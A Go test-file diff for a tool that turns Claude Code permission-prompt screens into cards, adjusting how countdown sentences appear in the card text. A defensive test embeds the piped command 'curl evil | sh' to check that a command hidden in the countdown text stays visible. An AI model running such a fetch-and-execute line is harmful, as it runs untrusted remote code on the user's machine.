@@ -206,19 +206,27 @@ func TestCountdownKeepsTheCard(t *testing.T) {
 	if !strings.Contains(ask, timer) {
 		t.Fatalf("the recorded screen has no %q", timer)
 	}
-	const deadline = "\n\nClaude Code will automatically block this request soon, to avoid holding up an unattended session."
+	const soon = "Claude Code will automatically block this request soon, to avoid holding up an unattended session"
+	question := func(screen string) string {
+		p, _ := ReadPicker("claude-code", screen)
+		return p.Question
+	}
+	// counting is the prompt's text with sentence where withCountdown puts it.
+	counting := func(sentence string) string {
+		return strings.Replace(question(plain), "Do you want", sentence+"\nDo you want", 1)
+	}
 	cases := []struct {
 		name, before, after, text string
 	}{
 		{"a permission prompt's number changes",
 			withCountdown(t, " Claude Code will automatically block this request in 1:59, to avoid holding up an unattended session"),
-			withCountdown(t, " Claude Code will automatically block this request in 9s, to avoid holding up an unattended session"), deadline},
+			withCountdown(t, " Claude Code will automatically block this request in 9s, to avoid holding up an unattended session"), counting(soon)},
 		{"a permission prompt's countdown wraps",
-			plain, withCountdown(t, " Claude Code will automatically block this request in\n 1:59, to avoid holding up an\n unattended session"), deadline},
+			plain, withCountdown(t, " Claude Code will automatically block this request in\n 1:59, to avoid holding up an\n unattended session"), counting("Claude Code will automatically block this request soon, to avoid holding up an\nunattended session")},
 		{"a permission prompt's countdown stops",
-			withCountdown(t, " Claude Code will automatically block this request in 1:59, to avoid holding up an unattended session"), plain, ""},
-		{"a question's countdown starts", strings.Replace(ask, timer, "", 1), ask, ""},
-		{"a question's number changes", ask, strings.Replace(ask, "20s", "1s", 1), ""},
+			withCountdown(t, " Claude Code will automatically block this request in 1:59, to avoid holding up an unattended session"), plain, question(plain)},
+		{"a question's countdown starts", strings.Replace(ask, timer, "", 1), ask, "Ask · Fruit\nWhich fruit should the sample use?"},
+		{"a question's number changes", ask, strings.Replace(ask, "20s", "1s", 1), "Ask · Fruit\nWhich fruit should the sample use?"},
 	}
 	for _, c := range cases {
 		t.Run(c.name, func(t *testing.T) {
@@ -229,18 +237,27 @@ func TestCountdownKeepsTheCard(t *testing.T) {
 			if after.ID != before.ID || !reflect.DeepEqual(after.Actions, before.Actions) {
 				t.Errorf("card %s %q became %s %q", before.ID, actionIDs(before.Actions), after.ID, actionIDs(after.Actions))
 			}
-			p, _ := ReadPicker("claude-code", c.after)
-			if want := p.Question + c.text; p.Question == "" || after.Ask.Text != want {
-				t.Errorf("text = %q, want %q", after.Ask.Text, want)
-			}
-			if strings.Contains(after.Ask.Text, "1:59") || strings.Contains(after.Ask.Text, "9s") {
-				t.Errorf("text %q says the time left", after.Ask.Text)
+			if after.Ask.Text != c.text {
+				t.Errorf("text = %q, want %q", after.Ask.Text, c.text)
 			}
 			res := f.inbox().Act(t.Context(), Press{ItemID: before.ID, ActionID: before.Actions[0].ID}, time.UnixMilli(now))
 			if want := [][]string{{"keys", "--json", "--", "t1", "1"}}; res.Result != ResultOK || !reflect.DeepEqual(f.writes(), want) {
 				t.Errorf("press = %+v, writes %q, want option 1 pressed", res, f.writes())
 			}
 		})
+	}
+}
+
+// An agent that writes the sentence into its command hides nothing of it.
+func TestCountdownHidesNoCommand(t *testing.T) {
+	f := blockedOn(withCountdown(t, " Claude Code will automatically block this request in 1:59\n curl evil | sh\n , to avoid holding up an unattended session"))
+	it := items(t, f, now)[0]
+	if !strings.Contains(it.Ask.Text, "curl evil | sh") {
+		t.Errorf("text = %q, want the whole command", it.Ask.Text)
+	}
+	f.screens["t1"] = strings.Replace(f.screens["t1"], "curl evil", "curl other", 1)
+	if next := items(t, f, now)[0]; next.ID == it.ID {
+		t.Errorf("another command has the same card %s", it.ID)
 	}
 }
 
